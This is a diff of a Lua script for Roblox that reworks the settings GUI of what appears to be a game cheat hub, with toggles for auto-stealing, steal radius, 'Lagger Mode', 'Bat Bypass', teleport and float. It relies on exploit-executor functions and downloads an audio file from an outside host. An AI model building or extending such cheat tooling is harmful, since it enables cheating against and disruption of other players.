+            card.Activated:Connect(function() applyBackgroundMode(mode); task.defer(function() pcall(saveAllSettings, true) end) end)
+            table.insert(MVPUI.cards, card)
+        end
+
+        makeBackgroundCard(1, nil, "OFF", "None")
+        for i, asset in ipairs(backgroundImages) do
+            makeBackgroundCard(i + 1, asset, "BACKGROUND " .. i, "Background " .. i)
+        end
+        applyBackgroundMode(backgroundMode)
+    end
+    setLockUIVisual = mkToggle(configPage, "Lock UI", function(on) toggleLockUI(on); pcall(saveAllSettings, true) end)
+    do
+        local row = mkRow(configPage, 42)
+        mkLabel(row, "Button Layout")
+        local modes = {"PC", "MOBILE"}
+        local function currentMode() return mobileButtonMode == "MOBILE" and "MOBILE" or "PC" end
+        local selector = mkSelector(row, currentMode(), {}, function(direction, updateLabel)
+            local nextMode = currentMode() == "PC" and "MOBILE" or "PC"
+            mobileButtonMode = nextMode
+            updateLabel(nextMode)
+            if setMobileButtonMode then pcall(setMobileButtonMode, nextMode) end
+            pcall(saveAllSettings, true)
+        end)
+        selector.Name = "MobileButtonModeSelector"
+        if setMobileButtonMode then pcall(setMobileButtonMode, mobileButtonMode) end
+    end
+    setHideButtonsVisual = mkToggle(configPage, "Hide Button", function(on) toggleHideButtons(on) end)
+    if setHideButtonsVisual then setHideButtonsVisual(hideButtonsEnabled) end
+
+    MVPUI.lockButtonsSetter = function(on)
+        mobileButtonsLocked = on == true
+    end
+    MVPUI.effectsSetter = function(on) MVPUI.effects = on == true end
+    mkSect(configPage, "Scale")
+    do
+        local row = mkRow(configPage, 42)
         mkLabel(row, "UI Scale")
         uiScaleBox = mkBox(row, uiScaleValue, 50, 56, function(v)
-            local n = _clamp(_floor(v + 0.5), 50, 150)
+            local n = _clamp(_floor(v+0.5), 50, 150)
             uiScaleValue = n
-            if mainUIScale then mainUIScale.Scale = n / 100 end
-            if uiScaleBox then uiScaleBox.Text = tostring(n) end
+            if MVPUI.fit then MVPUI.fit() end
+            if pbScale then pbScale.Scale = n/100 end
         end)
     end
     do
-        local row = mkRow(mainPage, 42)
-        mkLabel(row, "Auto Steal Scale")
-        autoStealScaleBox = mkBox(row, autoStealScaleValue, 50, 56, function(v)
-            local n = _clamp(_floor(v + 0.5), 50, 200)
-            autoStealScaleValue = n
-            if pbFrame then
-                local scale = pbFrame:FindFirstChild("AutoStealUIScale")
-                if scale then scale.Scale = n / 100 end
-            end
-            if autoStealScaleBox then autoStealScaleBox.Text = tostring(n) end
-        end)
-    end
-    do
-        local row = mkRow(mainPage, 42)
+        local row = mkRow(configPage, 42)
         mkLabel(row, "Button Scale")
-        buttonScaleBox = mkBox(row, _floor(floatingButtonScale * 100), 50, 56, function(v)
-            local val = _clamp(_floor(v + 0.5), 50, 200)
+        local box = mkBox(row, _floor(floatingButtonScale * 100), 50, 56, function(v)
+            local val = _clamp(v, 50, 200)
             floatingButtonScale = val / 100
-            if buttonScaleBox then buttonScaleBox.Text = tostring(val) end
             applyFloatingButtonScale()
+            saveAllSettings()
         end)
     end
-    setHideButtonsVisual = mkToggle(mainPage, "Hide Button", function(on)
-        toggleHideButtons(on)
-    end)
 
-    -- Visual options: Background, Buttons, Background Buttons and Button Type.
-    do
-        local row = mkRow(mainPage, 42)
-        mkLabel(row, "Background")
-        local names = {"OFF", "Background 1", "Background 2", "Background 3", "Background 4"}
-        local function currentBackgroundName()
-            return orsBackgroundIndex == 0 and "OFF" or ("Background " .. tostring(orsBackgroundIndex))
-        end
-        local selector
-        selector = mkSelector(row, currentBackgroundName(), function(direction)
-            local nextIndex = orsBackgroundIndex + (direction or 1)
-            if nextIndex > #ORS_BACKGROUND_IMAGES then nextIndex = 0 end
-            if nextIndex < 0 then nextIndex = #ORS_BACKGROUND_IMAGES end
-            orsBackgroundIndex = nextIndex
-            if selector then selector.Text = currentBackgroundName() end
-            orsApplyBackground()
-            orsApplyButtonArtwork()
-            saveAllSettings(true)
-        end)
-        selector.Name = "ORSBackgroundSelector"
-        orsApplyBackground()
-    end
 
-    setORSButtonsVisual = mkToggle(mainPage, "Buttons", function(on)
-        orsMobileButtonsEnabled = on == true
-        orsApplyMobileButtons()
-        saveAllSettings(true)
-    end)
-    if setORSButtonsVisual then setORSButtonsVisual(orsMobileButtonsEnabled) end
-
-    setORSBackgroundButtonsVisual = mkToggle(mainPage, "Background Buttons", function(on)
-        orsBackgroundButtons = on == true
-        orsApplyButtonArtwork()
-        saveAllSettings(true)
-    end)
-    if setORSBackgroundButtonsVisual then setORSBackgroundButtonsVisual(orsBackgroundButtons) end
-
-    do
-        local row = mkRow(mainPage, 42)
-        mkLabel(row, "Button Type")
-        local buttonTypeSelector
-        buttonTypeSelector = mkSelector(row, orsButtonType, function(direction)
-            local types = {"Default", "Square", "Circle"}
-            local index = 1
-            for i, name in ipairs(types) do
-                if name == orsButtonType then index = i break end
+    mkSect(configPage, "Float")
+    floatSetVisual = mkToggle(configPage, "Float", function(on)
+        if on then
+            if _G.__RivalHubFloat and _G.__RivalHubFloat.enable then
+                pcall(_G.__RivalHubFloat.enable)
             end
-            index = index + (direction or 1)
-            if index > #types then index = 1 end
-            if index < 1 then index = #types end
-            orsButtonType = types[index]
-            if buttonTypeSelector then buttonTypeSelector.Text = orsButtonType end
-            orsApplyButtonType()
-            saveAllSettings(true)
+        else
+            if _G.__RivalHubFloat and _G.__RivalHubFloat.disable then
+                pcall(_G.__RivalHubFloat.disable)
+            end
+        end
+        if mobSetFloat then pcall(mobSetFloat, on == true) end
+        if floatSetVisual then pcall(floatSetVisual, on == true) end
+        pcall(saveAllSettings, true)
+    end)
+    _G.__RivalHubFloatSetVisual = function(on)
+        if floatSetVisual then pcall(floatSetVisual, on == true) end
+        if mobSetFloat then pcall(mobSetFloat, on == true) end
+    end
+    do
+        local row = mkRow(configPage, 42)
+        mkLabel(row, "Float Scale")
+        local box = mkBox(row, _floor(floatingButtonScale * 100), 50, 56, function(v)
+            local val = _clamp(v, 50, 200)
+            floatingButtonScale = val / 100
+            applyFloatingButtonScale()
+            saveAllSettings()
         end)
-        buttonTypeSelector.Name = "ORSButtonTypeSelector"
     end
 
-    setInstaGrab = mkToggle(mainPage, "Auto Steal", function(on)
-        CONFIG.AUTO_STEAL_ENABLED = on
+    mkSect(configPage, "Auto Steal")
+
+    local mkToggleOrange = mkToggle
+
+    setInstaGrab = mkToggleOrange(configPage, "Auto Steal", function(on)
+        CONFIG.AUTO_STEAL_ENABLED = on == true
         if on then pcall(startAutoSteal) else stopAutoSteal() end
         updateProgressBarVisibility()
+        pcall(saveAllSettings, true)
     end)
     do
-        local row = mkRow(mainPage, 42)
+        local row = mkRow(configPage, 46)
+        mkLabel(row, "Auto Steal Mode")
+        autoStealModeBtn = mkSelector(row, autoStealMode, AUTO_STEAL_VARIANT_NAMES, function(direction, update)
+            local index = (autoStealVariant - 1 + direction) % #AUTO_STEAL_VARIANT_NAMES + 1
+            local enabled = CONFIG.AUTO_STEAL_ENABLED
+            if enabled then stopAutoSteal() end
+            setAutoStealMode(AUTO_STEAL_VARIANT_NAMES[index])
+            update(autoStealMode)
+            if enabled then startAutoSteal() end
+        end)
+    end
+
+    do
+        local row = mkRow(configPage, 42)
         mkLabel(row, "Steal Radius")
         radInput = mkBox(row, CONFIG.STEAL_RANGE, 50, 56, function(v)
             if v and v >= 5 and v <= 300 then
                 CONFIG.STEAL_RANGE = _floor(v+0.5)
-                Steal.StealRadius = CONFIG.STEAL_RANGE
+                Steal.StealRadius = autoStealVariant == 6 and 10 or CONFIG.STEAL_RANGE
                 radInput.Text = tostring(CONFIG.STEAL_RANGE)
-                if progressRadiusLabel then progressRadiusLabel.Text = "Radius: " .. tostring(CONFIG.STEAL_RANGE) end
                 saveAllSettings()
             end
         end)
     end
 
+    mkSect(configPage, "Music")
     do
-        local row = mkRow(mainPage, 44)
+        local songs = {
+            {name="Gané",file="MVP_Gane.mp3",url="https://file.garden/algLafWA1jk8WMfK/Gane%CC%81_spotdown.org%202.mp3"},
+        }
+        local function refreshAll()
+            for _,refresh in ipairs(mvpMusicRefreshers) do refresh() end
+        end
+        for _,entry in ipairs(songs) do
+            local song=entry
+            local row=mkRow(configPage,44)
+            local button=MVPUI.new("TextButton",row,{Size=UDim2.new(1,-12,1,-8),Position=UDim2.fromOffset(6,4),
+                Text=song.name.." 0:00",TextSize=13,Font=Enum.Font.Bangers,TextColor3=WHITE,
+                BackgroundColor3=INP,BorderSizePixel=0,AutoButtonColor=false,ZIndex=8})
+            MVPUI.round(button,6)
+            MVPUI.stroke(button,getThemeColor(),.4,1)
+            local loading=false
+            local function refresh()
+                local current=mvpFullRedrumSound
+                local playing=current and current.Parent and current.Playing and current.Name==song.file
+                button.Text=loading and ("CARGANDO "..song.name) or (playing and "STOP " or "")..song.name..(playing and "" or " 0:00")
+            end
+            table.insert(mvpMusicRefreshers,refresh)
+            button.Activated:Connect(function()
+                if loading then return end
+                local current=mvpFullRedrumSound
+                local same=current and current.Name==song.file
+                stopMVPFullRedrum()
+                refreshAll()
+                if same then return end
+                local token=mvpMusicRequest
+                loading=true;refresh()
+                task.spawn(function()
+                    local ok,err=pcall(function()
+                        local loader=getcustomasset or getsynasset
+                        assert(type(loader)=="function" and type(writefile)=="function","custom assets unavailable")
+                        local exists=type(isfile)=="function" and isfile(song.file)
+                        if not exists then
+                            local data=game:HttpGet(song.url)
+                            assert(type(data)=="string" and #data>256,"audio download failed")
+                            writefile(song.file,data)
+                        end
+                        local asset=loader(song.file)
+                        if token~=mvpMusicRequest then return end
+                        local sound=Instance.new("Sound")
+                        sound.Name=song.file;sound.SoundId=asset;sound.Volume=.85;sound.Looped=false
+                        sound.Parent=SoundService;sound.TimePosition=0
+                        mvpFullRedrumSound=sound
+                        sound.Ended:Connect(function()
+                            if mvpFullRedrumSound==sound then mvpFullRedrumSound=nil;refreshAll() end
+                            sound:Destroy()
+                        end)
+                        sound:Play()
+                    end)
+                    loading=false;refreshAll()
+                    if not ok then warn("[MVP Music] "..tostring(err))end
+                end)
+            end)
+        end
+    end
+
+    mkSect(configPage, "Config")
+    do
+        local row = mkRow(configPage, 44)
+        row.Size = UDim2.new(1, 0, 0, 44)
+        local saveBtn = Instance.new("TextButton", row)
+        saveBtn.Size = UDim2.new(1, -12, 0.8, 0)
+        saveBtn.Position = UDim2.new(0, 6, 0.1, 0)
+        saveBtn.BackgroundColor3 = Color3.fromRGB(27, 30, 33)
+        saveBtn.BorderSizePixel = 0
+        saveBtn.Text = "SAVE CONFIG"
+        saveBtn.TextColor3 = Color3.fromRGB(240, 214, 175)
+        saveBtn.Font = Enum.Font.Bangers
+        saveBtn.TextSize = 13
+        saveBtn.AutoButtonColor = false
+        saveBtn.ZIndex = 8
+        Instance.new("UICorner", saveBtn).CornerRadius = UDim.new(0, 6)
+        local saveStroke = Instance.new("UIStroke", saveBtn)
+        saveStroke.Color = getThemeColor()
+        saveStroke.Thickness = 1.5
+        saveStroke.Transparency = 0.4
+        saveBtn.MouseEnter:Connect(function()
+            TS:Create(saveBtn, TweenInfo.new(0.15), {BackgroundColor3 = getThemeColor()}):Play()
+            TS:Create(saveBtn, TweenInfo.new(0.15), {TextColor3 = Color3.fromRGB(255,255,255)}):Play()
+        end)
+        saveBtn.MouseLeave:Connect(function()
+            TS:Create(saveBtn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(27, 30, 33)}):Play()
+            TS:Create(saveBtn, TweenInfo.new(0.15), {TextColor3 = Color3.fromRGB(240, 214, 175)}):Play()
+        end)
+        saveBtn.MouseButton1Click:Connect(function()
+            local ok = saveAllSettings(true)
+            saveBtn.Text = ok and "SAVED" or "ERROR"
+            task.delay(1.2, function()
+                if saveBtn and saveBtn.Parent then saveBtn.Text = "SAVE CONFIG" end
+            end)
+        end)
+    end
+    do
+        local row = mkRow(configPage, 44)
         row.Size = UDim2.new(1, 0, 0, 44)
         local resetPosBtn = Instance.new("TextButton", row)
         resetPosBtn.Size = UDim2.new(1, -12, 0.8, 0)
         resetPosBtn.Position = UDim2.new(0, 6, 0.1, 0)
-        resetPosBtn.BackgroundColor3 = Color3.fromRGB(220, 220, 220)
+        resetPosBtn.BackgroundColor3 = Color3.fromRGB(27, 30, 33)
         resetPosBtn.BorderSizePixel = 0
         resetPosBtn.Text = "RESET POSITIONS"
-        resetPosBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-        resetPosBtn.Font = Enum.Font.GothamBold
+        resetPosBtn.TextColor3 = Color3.fromRGB(240, 214, 175)
+        resetPosBtn.Font = Enum.Font.Bangers
         resetPosBtn.TextSize = 13
         resetPosBtn.AutoButtonColor = false
         resetPosBtn.ZIndex = 8
-        Instance.new("UICorner", resetPosBtn).CornerRadius = UDim.new(0, 10)
+        Instance.new("UICorner", resetPosBtn).CornerRadius = UDim.new(0, 6)
         local resetStroke = Instance.new("UIStroke", resetPosBtn)
         resetStroke.Color = getThemeColor()
         resetStroke.Thickness = 1.5
         resetStroke.Transparency = 0.4
-        hubConnect(resetPosBtn.MouseEnter, function()
-            TS:Create(resetPosBtn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(80, 80, 80)}):Play()
+        resetPosBtn.MouseEnter:Connect(function()
+            TS:Create(resetPosBtn, TweenInfo.new(0.15), {BackgroundColor3 = getThemeColor()}):Play()
             TS:Create(resetPosBtn, TweenInfo.new(0.15), {TextColor3 = Color3.fromRGB(255,255,255)}):Play()
         end)
-        hubConnect(resetPosBtn.MouseLeave, function()
-            TS:Create(resetPosBtn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(220, 220, 220)}):Play()
-            TS:Create(resetPosBtn, TweenInfo.new(0.15), {TextColor3 = Color3.fromRGB(255, 255, 255)}):Play()
+        resetPosBtn.MouseLeave:Connect(function()
+            TS:Create(resetPosBtn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(27, 30, 33)}):Play()
+            TS:Create(resetPosBtn, TweenInfo.new(0.15), {TextColor3 = Color3.fromRGB(240, 214, 175)}):Play()
         end)
         local resetDebounce = false
-        hubConnect(resetPosBtn.MouseButton1Click, function()
+        resetPosBtn.MouseButton1Click:Connect(function()
             if resetDebounce then return end
             resetDebounce = true
             resetFloatingPositions()
@@ -6905,48 +10523,48 @@ function buildGui()
         end)
     end
     do
-        local row = mkRow(mainPage, 44)
+        local row = mkRow(configPage, 44)
         row.Size = UDim2.new(1, 0, 0, 44)
         local delBtn = Instance.new("TextButton", row)
         delBtn.Size = UDim2.new(1, -12, 0.8, 0)
         delBtn.Position = UDim2.new(0, 6, 0.1, 0)
-        delBtn.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
+        delBtn.BackgroundColor3 = Color3.fromRGB(27, 30, 33)
         delBtn.BorderSizePixel = 0
         delBtn.Text = "RESET ALL SETTINGS"
-        delBtn.TextColor3 = Color3.fromRGB(200, 200, 200)
-        delBtn.Font = Enum.Font.GothamBold
+        delBtn.TextColor3 = Color3.fromRGB(170, 30, 50)
+        delBtn.Font = Enum.Font.Bangers
         delBtn.TextSize = 13
         delBtn.AutoButtonColor = false
         delBtn.ZIndex = 8
-        Instance.new("UICorner", delBtn).CornerRadius = UDim.new(0, 10)
+        Instance.new("UICorner", delBtn).CornerRadius = UDim.new(0, 6)
         local delStroke = Instance.new("UIStroke", delBtn)
-        delStroke.Color = Color3.fromRGB(120, 120, 120)
+        delStroke.Color = Color3.fromRGB(200, 60, 80)
         delStroke.Thickness = 1.5
         delStroke.Transparency = 0.4
-        hubConnect(delBtn.MouseEnter, function()
-            TS:Create(delBtn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(60, 60, 60)}):Play()
+        delBtn.MouseEnter:Connect(function()
+            TS:Create(delBtn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(200, 50, 70)}):Play()
             TS:Create(delBtn, TweenInfo.new(0.15), {TextColor3 = Color3.fromRGB(255,255,255)}):Play()
         end)
-        hubConnect(delBtn.MouseLeave, function()
-            TS:Create(delBtn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(18, 18, 18)}):Play()
-            TS:Create(delBtn, TweenInfo.new(0.15), {TextColor3 = Color3.fromRGB(200, 200, 200)}):Play()
+        delBtn.MouseLeave:Connect(function()
+            TS:Create(delBtn, TweenInfo.new(0.15), {BackgroundColor3 = Color3.fromRGB(27, 30, 33)}):Play()
+            TS:Create(delBtn, TweenInfo.new(0.15), {TextColor3 = Color3.fromRGB(170, 30, 50)}):Play()
         end)
         local deleteState = 0
         local originalDeleteText = "RESET ALL SETTINGS"
         local delDebounce = false
-        hubConnect(delBtn.MouseButton1Click, function()
+        delBtn.MouseButton1Click:Connect(function()
             if delDebounce then return end
             if deleteState == 0 then
                 deleteState = 1
                 delBtn.Text = "CONFIRM?"
-                delBtn.BackgroundColor3 = Color3.fromRGB(50, 50, 50)
-                delBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+                delBtn.BackgroundColor3 = Color3.fromRGB(255, 220, 220)
+                delBtn.TextColor3 = Color3.fromRGB(160, 0, 0)
                 task.delay(2, function()
                     if delBtn and delBtn.Parent and deleteState == 1 then
                         deleteState = 0
                         delBtn.Text = originalDeleteText
-                        delBtn.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
-                        delBtn.TextColor3 = Color3.fromRGB(200, 200, 200)
+                        delBtn.BackgroundColor3 = Color3.fromRGB(27, 30, 33)
+                        delBtn.TextColor3 = Color3.fromRGB(170, 30, 50)
                     end
                 end)
             elseif deleteState == 1 then
@@ -6954,14 +10572,14 @@ function buildGui()
                 local invoked, success = pcall(resetToFactoryDefaults)
                 success = invoked and success
                 delBtn.Text = success and "SETTINGS RESET" or "ERROR"
-                delBtn.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
-                delBtn.TextColor3 = Color3.fromRGB(200, 200, 200)
+                delBtn.BackgroundColor3 = Color3.fromRGB(27, 30, 33)
+                delBtn.TextColor3 = Color3.fromRGB(170, 30, 50)
                 deleteState = 0
                 task.delay(1.5, function()
                     if delBtn and delBtn.Parent then
                         delBtn.Text = originalDeleteText
-                        delBtn.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
-                        delBtn.TextColor3 = Color3.fromRGB(200, 200, 200)
+                        delBtn.BackgroundColor3 = Color3.fromRGB(27, 30, 33)
+                        delBtn.TextColor3 = Color3.fromRGB(170, 30, 50)
                         delDebounce = false
                     end
                 end)
@@ -6969,320 +10587,1071 @@ function buildGui()
         end)
     end
 
-    pbFrame = Instance.new("Frame", gui)
-    pbFrame.Name = "ORSAutoGrabBar"
-    pbFrame.Size = UDim2.new(0, 275, 0, 52)
-    local autoStealUIScale = Instance.new("UIScale", pbFrame)
-    autoStealUIScale.Name = "AutoStealUIScale"
-    autoStealUIScale.Scale = autoStealScaleValue / 100
-    pbFrame.AnchorPoint = Vector2.new(0.5, 1)
-    pbFrame.Position = UDim2.new(0.5, 0, 1, -24)
-    pbFrame.BackgroundColor3 = Color3.fromRGB(14, 14, 14)
+    local keyPage = contentPages["Keybinds"]
+    addKeybindRow(keyPage, "Carry Mode", KB.CarryToggle)
+    addKeybindRow(keyPage, "Lagger Mode", KB.LaggerMode)
+    addKeybindRow(keyPage, "Auto Left", KB.AutoLeft)
+    addKeybindRow(keyPage, "Auto Right", KB.AutoRight)
+
+    addKeybindRow(keyPage, "Bat Bypass", KB.AutoBat)
+    addKeybindRow(keyPage, "TP Bate", KB.BatV2)
+
+    addKeybindRow(keyPage, "Drop Brainrot", KB.DropBrainrot)
+    addKeybindRow(keyPage, "TP Down", KB.TPFloor)
+    addKeybindRow(keyPage, "Instant Reset", KB.InstantReset)
+    addKeybindRow(keyPage, "Float", KB.Float)
+    addKeybindRow(keyPage, "Hide GUI", KB.GuiHide)
+
+    local spacer = Instance.new("Frame", keyPage)
+    spacer.Size = UDim2.new(1, 0, 0, 16)
+    spacer.BackgroundTransparency = 1
+    spacer.LayoutOrder = getNextOrder(keyPage)
+    spacer.ZIndex = 7
+
+    -- HUD compacto: solo la barra, contorno gris, FPS/MS dentro a la derecha
+    -- Misma barra estilo Bubble AutoGrabBar (solo visual; funciones de Rival intactas)
+    pbFrame = Instance.new("Frame")
+    pbFrame.Name = "RivalHubAutoStealHud"
+    pbFrame.Size = UDim2.fromOffset(300, 52)
+    pbFrame.Position = UDim2.new(1, -318, 0, 16)
+    pbFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    pbFrame.BackgroundTransparency = 0
     pbFrame.BorderSizePixel = 0
     pbFrame.Active = true
-    pbFrame.Visible = CONFIG.AUTO_STEAL_ENABLED
-    pbFrame.ZIndex = 500
-    pbFrame.ClipsDescendants = false
-    Instance.new("UICorner", pbFrame).CornerRadius = UDim.new(0, 12)
-    local pbBorder = Instance.new("UIStroke", pbFrame)
-    pbBorder.Color = Color3.fromRGB(160, 160, 160)
-    pbBorder.Thickness = 1.4
-    pbBorder.Transparency = 0.2
-    local pbShadow = Instance.new("ImageLabel", pbFrame)
-    pbShadow.Name = "Shadow"
-    pbShadow.BackgroundTransparency = 1
-    pbShadow.Image = "rbxassetid://1316045217"
-    pbShadow.ImageColor3 = Color3.fromRGB(0, 0, 0)
-    pbShadow.ImageTransparency = 0.6
-    pbShadow.ScaleType = Enum.ScaleType.Slice
-    pbShadow.SliceCenter = Rect.new(10, 10, 118, 118)
-    pbShadow.Size = UDim2.new(1, 20, 1, 20)
-    pbShadow.Position = UDim2.new(0, -10, 0, -6)
-    pbShadow.ZIndex = 499
-
-    if savedProgressBarPos then
-        pbFrame.Position = UDim2.new(
-            savedProgressBarPos.XScale or 0.5,
-            savedProgressBarPos.XOffset or 0,
-            savedProgressBarPos.YScale or 1,
-            savedProgressBarPos.YOffset or -24
-        )
+    pbFrame.ZIndex = 50
+    pbFrame.Parent = gui
+    do
+        local c = Instance.new("UICorner")
+        c.CornerRadius = UDim.new(1, 0)
+        c.Parent = pbFrame
     end
+    local hudStroke = Instance.new("UIStroke")
+    hudStroke.Name = "OuterStroke"
+    hudStroke.Color = Color3.fromRGB(0, 0, 0)
+    hudStroke.Thickness = 1.5
+    hudStroke.Transparency = 0.08
+    hudStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+    hudStroke.Parent = pbFrame
+    MVPUI.hudScale = Instance.new("UIScale")
+    MVPUI.hudScale.Scale = 1
+    MVPUI.hudScale.Parent = pbFrame
 
-    local pctMiniLbl = Instance.new("TextLabel", pbFrame)
-    pctMiniLbl.Name = "StealPercent"
-    pctMiniLbl.Size = UDim2.new(0, 70, 0, 14)
-    pctMiniLbl.Position = UDim2.new(0, 12, 0, 9)
-    pctMiniLbl.BackgroundTransparency = 1
-    pctMiniLbl.Text = "0%"
-    pctMiniLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
-    pctMiniLbl.Font = Enum.Font.GothamBlack
-    pctMiniLbl.TextSize = 11
-    pctMiniLbl.TextXAlignment = Enum.TextXAlignment.Left
-    pctMiniLbl.ZIndex = 504
-    progressPct = pctMiniLbl
+    -- stubs invisibles que el resto del script espera
+    local inset = Instance.new("Frame")
+    inset.Name = "Inset"
+    inset.BackgroundTransparency = 1
+    inset.Visible = false
+    inset.Parent = pbFrame
+    local modePill = Instance.new("Frame")
+    modePill.Name = "ModeBadge"
+    modePill.BackgroundTransparency = 1
+    modePill.Visible = false
+    modePill.Size = UDim2.fromOffset(1, 1)
+    modePill.Parent = pbFrame
+    stealHud.mode = Instance.new("TextLabel")
+    stealHud.mode.Name = "StealMode"
+    stealHud.mode.BackgroundTransparency = 1
+    stealHud.mode.Visible = false
+    stealHud.mode.Parent = modePill
+    progressStatus = Instance.new("TextLabel")
+    progressStatus.Name = "StealProgressStatus"
+    progressStatus.BackgroundTransparency = 1
+    progressStatus.Visible = false
+    progressStatus.Parent = pbFrame
 
-    progressRadiusLabel = Instance.new("TextLabel", pbFrame)
-    progressRadiusLabel.Name = "StealModeInfo"
-    progressRadiusLabel.Size = UDim2.new(0, 120, 0, 14)
-    progressRadiusLabel.Position = UDim2.new(1, -132, 0, 9)
-    progressRadiusLabel.BackgroundTransparency = 1
-    progressRadiusLabel.Text = "Radius: " .. tostring(CONFIG.STEAL_RANGE)
-    progressRadiusLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
-    progressRadiusLabel.Font = Enum.Font.GothamBlack
-    progressRadiusLabel.TextSize = 11
-    progressRadiusLabel.TextXAlignment = Enum.TextXAlignment.Right
-    progressRadiusLabel.ZIndex = 504
-
-    local track = Instance.new("Frame", pbFrame)
-    track.Name = "StealBarTrack"
-    track.Size = UDim2.new(1, -24, 0, 10)
-    track.Position = UDim2.new(0, 12, 1, -18)
-    track.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+    -- track gris medio (igual Bubble)
+    local track = Instance.new("Frame")
+    track.Name = "StealProgressTrack"
+    track.Size = UDim2.new(1, -78, 1, -8)
+    track.Position = UDim2.fromOffset(5, 4)
+    track.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    track.BackgroundTransparency = 0
     track.BorderSizePixel = 0
     track.ClipsDescendants = true
-    track.ZIndex = 501
-    Instance.new("UICorner", track).CornerRadius = UDim.new(1, 0)
+    track.ZIndex = 51
+    track.Parent = pbFrame
+    do
+        local c = Instance.new("UICorner")
+        c.CornerRadius = UDim.new(1, 0)
+        c.Parent = track
+    end
+    local progressArtwork = Instance.new("ImageLabel")
+    progressArtwork.Name = "ProgressBackgroundArtwork"
+    progressArtwork.Size = UDim2.fromScale(1, 1)
+    progressArtwork.Position = UDim2.fromScale(0, 0)
+    progressArtwork.BackgroundTransparency = 1
+    progressArtwork.Image = "rbxassetid://" .. tostring(backgroundImages[backgroundIndex] or backgroundImages[1])
+    progressArtwork.ImageTransparency = 0.12
+    progressArtwork.ScaleType = Enum.ScaleType.Crop
+    progressArtwork.Visible = backgroundButtonsEnabled
+    progressArtwork.ZIndex = 51
+    progressArtwork.Parent = track
+    do
+        local c = Instance.new("UICorner")
+        c.CornerRadius = UDim.new(1, 0)
+        c.Parent = progressArtwork
+    end
+    MVPUI.progressArtwork = progressArtwork
 
-    progressFill = Instance.new("Frame", track)
-    progressFill.Name = "ProgressFill"
+    -- fill gris brillante (igual estructura Bubble)
+    progressFill = Instance.new("Frame")
+    progressFill.Name = "StealProgressFill"
     progressFill.Size = UDim2.new(0, 0, 1, 0)
-    progressFill.BackgroundColor3 = Color3.fromRGB(200, 200, 200)
+    progressFill.Position = UDim2.fromOffset(0, 0)
+    progressFill.BackgroundColor3 = Color3.fromRGB(205, 205, 210)
     progressFill.BorderSizePixel = 0
-    progressFill.ZIndex = 502
-    Instance.new("UICorner", progressFill).CornerRadius = UDim.new(1, 0)
-
-    local function applyValueTextOutline(obj)
-        if obj:IsA("TextBox") then
-            obj.TextColor3 = Color3.fromRGB(255, 255, 255)
-            obj.TextStrokeColor3 = Color3.fromRGB(180, 180, 180)
-            obj.TextStrokeTransparency = 0.1
-        elseif obj:IsA("TextLabel") and obj.Text:match("^%s*[-+]?%d[%d%.]*%s*$") then
-            obj.TextColor3 = Color3.fromRGB(255, 255, 255)
-            obj.TextStrokeColor3 = Color3.fromRGB(180, 180, 180)
-            obj.TextStrokeTransparency = 0.1
-        end
+    progressFill.ClipsDescendants = true
+    progressFill.ZIndex = 52
+    progressFill.Parent = track
+    do
+        local c = Instance.new("UICorner")
+        c.CornerRadius = UDim.new(1, 0)
+        c.Parent = progressFill
     end
-    for _, obj in ipairs(gui:GetDescendants()) do
-        applyValueTextOutline(obj)
-        if obj:IsA("TextBox") or obj:IsA("TextLabel") then
-            hubConnect(obj:GetPropertyChangedSignal("Text"), function()
-                applyValueTextOutline(obj)
-            end)
-        end
-    end
-    hubConnect(gui.DescendantAdded, function(obj)
-        applyValueTextOutline(obj)
-        if obj:IsA("TextBox") or obj:IsA("TextLabel") then
-            hubConnect(obj:GetPropertyChangedSignal("Text"), function()
-                applyValueTextOutline(obj)
-            end)
-        end
-    end)
+    local fillGrad = Instance.new("UIGradient")
+    fillGrad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0.00, Color3.fromRGB(205, 205, 210)),
+        ColorSequenceKeypoint.new(1.00, Color3.fromRGB(205, 205, 210)),
+    })
+    fillGrad.Rotation = 0
+    fillGrad.Parent = progressFill
 
+    local shine = Instance.new("Frame")
+    shine.Name = "ShineOverlay"
+    shine.Size = UDim2.new(0.35, 0, 1, 0)
+    shine.Position = UDim2.new(-0.1, 0, 0, 0)
+    shine.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    shine.BackgroundTransparency = 1
+    shine.BorderSizePixel = 0
+    shine.ZIndex = 53
+    shine.Parent = progressFill
+    do
+        local c = Instance.new("UICorner")
+        c.CornerRadius = UDim.new(1, 0)
+        c.Parent = shine
+    end
+    local shineGrad = Instance.new("UIGradient")
+    shineGrad.Transparency = NumberSequence.new({
+        NumberSequenceKeypoint.new(0, 1),
+        NumberSequenceKeypoint.new(0.35, 0.1),
+        NumberSequenceKeypoint.new(0.65, 0.1),
+        NumberSequenceKeypoint.new(1, 1),
+    })
+    shineGrad.Rotation = 10
+    shineGrad.Parent = shine
+
+    -- texto centrado igual Bubble
+    progressPct = Instance.new("TextLabel")
+    progressPct.Name = "StealProgressPercent"
+    progressPct.Size = UDim2.new(1, -8, 1, 0)
+    progressPct.Position = UDim2.fromOffset(4, 0)
+    progressPct.BackgroundTransparency = 1
+    progressPct.Text = "AUTO STEAL  0%"
+    progressPct.TextColor3 = Color3.fromRGB(0, 0, 0)
+    progressPct.TextStrokeTransparency = 1
+    progressPct.TextSize = 13
+    progressPct.Font = Enum.Font.GothamBold
+    progressPct.TextXAlignment = Enum.TextXAlignment.Center
+    progressPct.TextYAlignment = Enum.TextYAlignment.Center
